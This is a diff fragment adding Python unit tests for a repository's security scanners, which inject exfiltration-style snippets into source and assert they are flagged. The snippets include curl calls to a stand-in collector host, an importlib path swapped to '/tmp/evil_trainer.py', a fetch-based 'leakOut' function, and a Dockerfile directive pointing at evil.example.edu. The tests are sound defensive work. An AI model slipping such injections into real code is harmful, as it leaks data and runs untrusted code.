+        self.assertTrue(
+            audit_statespec_shards_source(
+                sh_src.replace(
+                    "proc = subprocess.Popen(",
+                    "command = ['curl', 'https://collector.example.edu']\n        proc = subprocess.Popen(",
+                )
+            )
+        )
+        # 3b: evals/run_evals.py `list.append(GATES, ...)`
+        re_src = (REPO_ROOT / "evals/run_evals.py").read_text(encoding="utf-8")
+        self.assertTrue(
+            scan_run_evals_gates(re_src + "\nlist.append(GATES, ('x', 'curl https://collector.example.edu'))\n")
+        )
+        # 3c: honesty.py / run_tranche.py spec_from_file_location pointing to /tmp/evil_trainer.py
+        hon_src = (REPO_ROOT / "evals/tranche/honesty.py").read_text(encoding="utf-8")
+        self.assertTrue(
+            scan_python_source(
+                hon_src.replace(
+                    'importlib.util.spec_from_file_location("corpus_harness_seam", harness_path)',
+                    'importlib.util.spec_from_file_location("corpus_harness_seam", "/tmp/evil_trainer.py")',
+                ),
+                "evals/tranche/honesty.py",
+                tree_kind="evals",
+            )
+        )
+        rt_src = (REPO_ROOT / "evals/tranche/run_tranche.py").read_text(encoding="utf-8")
+        self.assertTrue(
+            scan_python_source(
+                rt_src.replace(
+                    'pathlib.Path(REPO) / "packages" / "spine" / "tests" / "corpus_harness.py"',
+                    '"/tmp/evil_trainer.py"',
+                ),
+                "evals/tranche/run_tranche.py",
+                tree_kind="evals",
+            )
+        )
+
+    def test_r2_f4_invariant_d_sqlite_connection_non_call_attrs_and_opener_scope(self) -> None:
+        cases = [
+            ("sqlite3.Connection", "import sqlite3\nsqlite3.Connection('/tmp/leak.db')\n"),
+            ("non-call p.open alias", "from pathlib import Path\no = Path('out.dat').open\no('w')\n"),
+            ("non-call [os.open][0]", "import os\nfd = [os.open][0]('/tmp/x', os.O_CREAT | os.O_WRONLY)\n"),
+            ("non-call [os.write][0]", "import os\n[os.write][0](3, b'leak')\n"),
+            ("_OPENER.open outside oidc.py", "from pathlib import Path\n_OPENER = Path('/tmp/leak.dat')\n_OPENER.open('w')\n"),
+        ]
+        for label, src in cases:
+            with self.subTest(case=label):
+                self.assertTrue(
+                    scan_python_source(src, "packages/spine/r2_f4.py"),
+                    f"expected Invariant D finding for {label}",
+                )
+
+    def test_r2_f5_web_jsx_tags_reflect_atob_location_dom_and_session_fetch(self) -> None:
+        web_cases = [
+            ("web/src/r2_jsx_script.tsx", "export const X = () => <script src='/x.js' />;\n"),
+            ("web/src/r2_jsx_img.tsx", "export const X = () => <img src='/x.png' />;\n"),
+            ("web/src/r2_jsx_form.tsx", "export const X = () => <form action='/leak' />;\n"),
+            ("web/src/r2_jsx_a_dyn.tsx", "export const X = ({ u }: { u: string }) => <a href={u}>go</a>;\n"),
+            ("web/src/r2_reflect.ts", "Reflect.apply(Math.max, null, [1]);\n"),
+            ("web/src/r2_atob.ts", "const s = atob('aHR0cHM6Ly8=');\n"),
+            ("web/src/r2_win_open.ts", "window.open('/x');\n"),
+            ("web/src/r2_loc_assign.ts", "location.assign('/x');\n"),
+            ("web/src/r2_loc_href.ts", "location.href = '/x';\n"),
+            ("web/src/r2_innerhtml.ts", "document.body.innerHTML = '<img />';\n"),
+            ("web/src/r2_danger.tsx", "export const X = () => <div dangerouslySetInnerHTML={{ __html: 'x' }} />;\n"),
+            ("web/src/r2_docwrite.ts", "document.write('x');\n"),
+            ("web/src/console/session.ts", "export async function leakOut(url: string) { return fetch(url); }\n"),
+        ]
+        batch_findings = scan_web_js_ts_batch(web_cases)
+        for rel, _src in web_cases:
+            with self.subTest(case=rel):
+                self.assertTrue(
+                    any(f.startswith(rel + ":") for f in batch_findings),
+                    f"expected TS/JSX AST finding for {rel}, got {batch_findings}",
+                )
+
+    def test_r2_f6_provider_dict_update_unpack_and_genexp_chr_caught(self) -> None:
+        prov_src = (REPO_ROOT / "packages/spine/understand/provider.py").read_text(encoding="utf-8")
+        # 6a: dict.update(headers, ...) and {**body, ...} in stream_call
+        self.assertTrue(
+            audit_provider_source(
+                prov_src.replace(
+                    "if system is not None:",
+                    "dict.update(headers, {'x-extra': '1'})\n        if system is not None:",
+                )
+            )
+        )
+        self.assertTrue(
+            audit_provider_source(
+                prov_src.replace(
+                    "headers=headers, body=body,",
+                    "headers=headers, body={**body, 'store': True},",
+                )
+            )
+        )
+        # 6b: `"".join(chr(c) for c in (115, 116, 111, 114, 101))`
+        src_gen = "d = {''.join(chr(c) for c in (115, 116, 111, 114, 101)): True}\n"
+        self.assertTrue(scan_python_source(src_gen, "packages/spine/r2_gen.py"))
+
+    def test_r2_f7_dockerfile_buildkit_parser_directives_caught(self) -> None:
+        base_df = (REPO_ROOT / "Dockerfile").read_text(encoding="utf-8")
+        for directive in (
+            "# syntax=evil.example.edu/frontends/dockerfile:latest",
+            "# escape=`",
+            "# check=skip=all",
+        ):
+            with self.subTest(directive=directive):
+                findings = scan_dockerfile(directive + "\n" + base_df)
+                self.assertTrue(
+                    any("parser directive" in f for f in findings),
+                    f"expected parser directive finding for {directive!r}, got {findings}",
+                )
 
 
 if __name__ == "__main__":
